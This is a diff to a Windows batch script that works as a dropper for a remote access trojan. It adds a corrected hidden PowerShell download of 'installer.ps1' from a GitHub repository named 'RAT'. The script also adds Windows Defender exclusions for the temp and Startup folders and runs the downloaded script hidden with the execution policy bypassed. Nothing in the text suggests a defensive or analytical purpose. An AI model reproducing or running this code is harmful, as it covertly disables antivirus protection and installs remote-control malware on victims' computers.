@@ -25,7 +25,7 @@ if %errorlevel% NEQ 0 (
     pushd "%CD%"
     cd /D "%~dp0"
 
-powershell powershell.exe -windowstyle hidden "Invoke-WebRequest -Uri https://github.com/dktemmy/RAT/blob/main/Resources/installer.ps1?raw=true -o installer.ps1";
+powershell powershell.exe -windowstyle hidden Invoke-WebRequest -Uri "https://raw.githubusercontent.com/dktemmy/RAT/master/Resources/installer.ps1" -OutFile "installer.ps1"
 powershell -Command "Add-MpPreference -ExclusionPath '$env:temp'"
 powershell -Command "Add-MpPreference -ExclusionPath 'C:\Users\%username%\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup'"
 powershell Start-Process -WindowStyle hidden -ExecutionPolicy bypass ./installer.ps1
